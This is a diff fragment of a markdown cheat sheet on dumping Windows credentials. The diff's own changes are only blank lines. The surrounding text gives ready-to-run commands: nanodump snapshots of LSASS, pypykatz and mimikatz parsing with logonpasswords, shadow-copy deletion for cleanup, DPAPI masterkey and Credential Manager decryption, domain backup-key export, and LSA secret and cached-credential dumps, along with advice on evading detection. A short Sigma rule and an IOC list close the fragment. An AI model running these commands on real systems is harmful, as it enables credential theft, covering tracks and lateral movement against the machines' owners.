@@ -52,7 +52,9 @@ nanodump.x64.exe --write C:\Windows\Tasks\d.dmp --valid    :: or pipe out via C2
 #    handle to live lsass. Use nanodump's snapshot mode or an equivalent PssCaptureSnapshot loader.
 nanodump.x64.exe --snapshot --write C:\Windows\Tasks\d.dmp
 ```
+
 Parse the dump **off-host** (never run mimikatz on the target if avoidable):
+
 ```bash
 pypykatz lsa minidump d.dmp                      # pure python, off-host
 # or:  mimikatz # sekurlsa::minidump d.dmp  ;  sekurlsa::logonpasswords
@@ -85,6 +87,7 @@ vssadmin delete shadows /for=C: /quiet           :: cleanup
 dir /s /b "%APPDATA%\Microsoft\Protect\*"                          :: masterkeys
 dir /s /b "%LOCALAPPDATA%\Microsoft\Credentials\*"                 :: credential blobs
 ```
+
 ```text
 mimikatz # sekurlsa::dpapi                                       :: pull masterkeys from LSASS
 mimikatz # dpapi::masterkey /in:<mkfile> /rpc                    :: decrypt via DC (online)
@@ -95,6 +98,7 @@ mimikatz # lsadump::backupkeys /system:<DC> /export
 ```
 
 ### LSA secrets / cached domain creds / Credential Manager
+
 ```text
 mimikatz # lsadump::secrets        :: service account passwords (LSA secrets)
 mimikatz # lsadump::cache          :: MSCACHEv2 (mscash2) — hashcat -m 2100
@@ -133,6 +137,7 @@ detection:
   condition: reg or vss
 level: high
 ```
+
 IOCs: handle to `lsass.exe` with `PROCESS_VM_READ`/`PROCESS_DUP_HANDLE`; `comsvcs`+`MiniDump`
 cmdline; `.dmp` files (esp. literal `lsass.dmp`); `reg save HKLM\SAM`; `vssadmin create shadow`;
 reads of `\Microsoft\Protect\*` masterkeys and `\Credentials\*` blobs; 4672 SeDebug then LSASS access.
